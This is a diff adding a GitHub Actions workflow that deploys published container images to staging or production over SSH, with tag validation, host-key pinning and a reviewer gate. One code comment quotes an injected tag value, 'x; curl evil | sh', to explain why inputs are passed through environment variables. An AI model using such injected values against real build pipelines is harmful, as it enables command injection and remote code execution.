@@ -1,0 +1,140 @@
+# Promote one published version to an environment (T-46). Nothing is built here: CI (ci.yml, `publish`) already built, scanned and pushed
+# the images as ghcr.io/<owner>/<repo>/<name>:<first 12 characters of the commit>, and this deploys exactly that tag.
+#
+#   staging     after CI succeeds on main, if the repository variable AUTO_DEPLOY_STAGING is `true` (off until a staging host exists)
+#   production  only by hand: Actions > Deploy > Run workflow, with the tag that ran on staging. Reviewers approve it first
+#               (Settings > Environments > production > Required reviewers: configuration, not code; docs/runbook-rollback.md)
+#   rollback    the same run with an earlier tag; it never rolls the database back
+#
+# The target is a host reached over SSH that runs Docker Compose (deploy/deploy.sh). Per environment, set in Settings > Environments:
+#   variables  DEPLOY_HOST, DEPLOY_USER, DEPLOY_DIR (a folder on the host that holds that environment's .env)
+#   secrets    DEPLOY_SSH_KEY (private key), DEPLOY_KNOWN_HOSTS (the host's line from `ssh-keyscan`, so the host is checked, not trusted on first use)
+# The host's .env stays on the host and is never copied. The host also needs to be logged in to ghcr.io (a read-only token, once).
+name: Deploy
+
+on:
+  workflow_run:
+    workflows: [CI]
+    types: [completed]
+    branches: [main]
+  workflow_dispatch:
+    inputs:
+      environment:
+        description: Where to deploy
+        type: choice
+        options: [staging, production]
+        required: true
+      tag:
+        description: The published tag, the first 12 characters of the commit (see the CI run's summary)
+        type: string
+        required: true
+
+permissions:
+  contents: read
+  packages: read
+
+jobs:
+  deploy:
+    # Automatic runs: only a pushed commit that passed CI, and only when staging auto-deploy has been switched on. A scheduled CI run is
+    # also on main but publishes nothing, so it must not trigger a deploy.
+    if: >-
+      github.event_name == 'workflow_dispatch' ||
+      (vars.AUTO_DEPLOY_STAGING == 'true' &&
+       github.event.workflow_run.conclusion == 'success' &&
+       github.event.workflow_run.event == 'push')
+    runs-on: ubuntu-latest
+    # The environment is what asks for approval (production) and holds the host and the key. Two deploys to one environment queue; a
+    # deploy is never cancelled by a newer one, because that could stop it halfway through a migration.
+    environment: ${{ inputs.environment || 'staging' }}
+    concurrency:
+      group: deploy-${{ inputs.environment || 'staging' }}
+      cancel-in-progress: false
+    env:
+      ENVIRONMENT: ${{ inputs.environment || 'staging' }}
+      # Inputs reach the shell only through the environment, never pasted into the script text (a tag like `x; curl evil | sh` is then data).
+      TAG_INPUT: ${{ inputs.tag || github.event.workflow_run.head_sha }}
+    steps:
+      - name: Work out the tag
+        run: |
+          tag="${TAG_INPUT::12}"
+          if ! [[ "$tag" =~ ^[0-9a-f]{12}$ ]]; then
+            echo "::error::'$TAG_INPUT' is not a commit tag (12 hexadecimal characters)"
+            exit 1
+          fi
+          echo "TAG=$tag" >> "$GITHUB_ENV"
+      # The compose file and the script of the commit being deployed (full history, because the tag is a short hash): a rollback must
+      # run the old version with the old compose file, not today's.
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - name: Use the files of that commit
+        run: git checkout --detach "$TAG"
+      - name: Check the images exist, and record which bytes will run
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          repo="ghcr.io/${GITHUB_REPOSITORY,,}"
+          echo "$GH_TOKEN" | docker login ghcr.io -u "$GITHUB_ACTOR" --password-stdin
+          {
+            echo "### $ENVIRONMENT: \`$TAG\`"
+            echo "| image | digest |"
+            echo "|---|---|"
+            for name in api migrate web; do
+              digest=$(docker buildx imagetools inspect "$repo/$name:$TAG" | sed -n 's/^Digest: *//p' | head -1)
+              if [ -z "$digest" ]; then
+                echo "::error::$repo/$name:$TAG is not in the registry. Was it published by CI on main?"
+                exit 1
+              fi
+              echo "| $name | \`$digest\` |"
+            done
+          } | tee -a "$GITHUB_STEP_SUMMARY"
+      - name: Check the target is configured
+        env:
+          DEPLOY_HOST: ${{ vars.DEPLOY_HOST }}
+          DEPLOY_USER: ${{ vars.DEPLOY_USER }}
+          DEPLOY_DIR: ${{ vars.DEPLOY_DIR }}
+          DEPLOY_SSH_KEY: ${{ secrets.DEPLOY_SSH_KEY }}
+          DEPLOY_KNOWN_HOSTS: ${{ secrets.DEPLOY_KNOWN_HOSTS }}
+        run: |
+          missing=""
+          for v in DEPLOY_HOST DEPLOY_USER DEPLOY_DIR DEPLOY_SSH_KEY DEPLOY_KNOWN_HOSTS; do
+            [ -n "${!v}" ] || missing="$missing $v"
+          done
+          if [ -n "$missing" ]; then
+            echo "::error::Nothing was deployed. Not set for the $ENVIRONMENT environment:$missing"
+            exit 1
+          fi
+          umask 077
+          printf '%s\n' "$DEPLOY_SSH_KEY" > "$RUNNER_TEMP/key"
+          printf '%s\n' "$DEPLOY_KNOWN_HOSTS" > "$RUNNER_TEMP/known_hosts"
+      # Two steps, so the log shows the stage that failed. A failed migration ends the run here: the rollout step never starts and the
+      # old version keeps serving (docs/runbook-migrations.md).
+      - name: Copy the script and compose file to the host
+        env:
+          DEPLOY_HOST: ${{ vars.DEPLOY_HOST }}
+          DEPLOY_USER: ${{ vars.DEPLOY_USER }}
+          DEPLOY_DIR: ${{ vars.DEPLOY_DIR }}
+        run: |
+          scp -i "$RUNNER_TEMP/key" -o UserKnownHostsFile="$RUNNER_TEMP/known_hosts" -o StrictHostKeyChecking=yes -o BatchMode=yes \
+            deploy/deploy.sh compose.yaml "$DEPLOY_USER@$DEPLOY_HOST:$DEPLOY_DIR/"
+      - name: Migrate
+        env:
+          DEPLOY_HOST: ${{ vars.DEPLOY_HOST }}
+          DEPLOY_USER: ${{ vars.DEPLOY_USER }}
+          DEPLOY_DIR: ${{ vars.DEPLOY_DIR }}
+        run: |
+          repo="ghcr.io/${GITHUB_REPOSITORY,,}"
+          ssh -i "$RUNNER_TEMP/key" -o UserKnownHostsFile="$RUNNER_TEMP/known_hosts" -o StrictHostKeyChecking=yes -o BatchMode=yes \
+            "$DEPLOY_USER@$DEPLOY_HOST" "cd '$DEPLOY_DIR' && IMAGE_REPO='$repo' sh ./deploy.sh '$TAG' migrate"
+      - name: Roll out
+        env:
+          DEPLOY_HOST: ${{ vars.DEPLOY_HOST }}
+          DEPLOY_USER: ${{ vars.DEPLOY_USER }}
+          DEPLOY_DIR: ${{ vars.DEPLOY_DIR }}
+        run: |
+          repo="ghcr.io/${GITHUB_REPOSITORY,,}"
+          ssh -i "$RUNNER_TEMP/key" -o UserKnownHostsFile="$RUNNER_TEMP/known_hosts" -o StrictHostKeyChecking=yes -o BatchMode=yes \
+            "$DEPLOY_USER@$DEPLOY_HOST" "cd '$DEPLOY_DIR' && IMAGE_REPO='$repo' sh ./deploy.sh '$TAG' rollout"
+      - name: Remove the key
+        if: always()
+        run: rm -f "$RUNNER_TEMP/key" "$RUNNER_TEMP/known_hosts"
